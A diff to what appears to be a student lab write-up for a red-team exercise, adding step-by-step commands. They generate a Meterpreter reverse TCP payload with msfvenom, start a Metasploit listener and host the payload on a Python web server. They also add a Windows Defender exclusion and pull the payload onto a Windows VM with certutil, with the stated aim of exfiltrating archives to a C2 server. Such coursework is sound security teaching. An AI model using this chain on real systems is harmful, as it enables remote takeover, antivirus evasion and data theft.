@@ -293,3 +293,43 @@ del C:\temp\setup.inf C:\temp\setup.rpt
 #### Objective: Establish a reverse shell and exfiltrate the compressed archives to your C2 server.
 
 ### Part A: Reverse Shell Setup
+1. Generate the payload on Kali. Open a terminal on Kali and run:
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.25 LPORT=5555 -f exe -o payload.exe
+```
+
+#### The `-p` flag picks the payload (a Meterpreter reverse TCP shell for Windows), LHOST is where it calls back to, my Kali IP, LPORT is the port it calls on (5555, since 4444 is banned), `-f exe` makes it a Windows executable, and `-o payload.exe` names the output file. 
+#### Note where my terminal is sitting when I run this (type pwd), because that's where payload.exe gets created.
+
+* Output Screenshot:
+<img width="698" height="328" alt="image" src="https://github.com/user-attachments/assets/35cdff19-2e35-42a0-aa25-b782a97301bc" />
+
+2. Start the listener on Kali. 
+#### The listener has to be running and waiting before you run the payload on Windows, or the call home hits nothing. Launch Metasploit:
+```
+msfconsole -q
+```
+* Then one line at a time:
+```
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.0.17.25
+set LPORT 5555
+exploit
+```
+* After exploit: Leave that terminal alone, it needs to stay running
+
+3. Get `payload.exe` onto the Windows VM: 
+#### The quickest way is a tiny web server on Kali. Open a second Kali terminal (don't touch the listener one), move to the folder holding payload.exe, and run:
+
+```
+python3 -m http.server 8000
+```
+4. Add an exclusion via Admin PowerShell:
+```
+Add-MpPreference -ExclusionPath "C:\temp"
+```
+5. Now on the Windows VM, as champuser, open a Command Prompt and pull it down:
+```
+certutil -urlcache -f http://10.0.17.25:8000/payload.exe payload.exe
+```
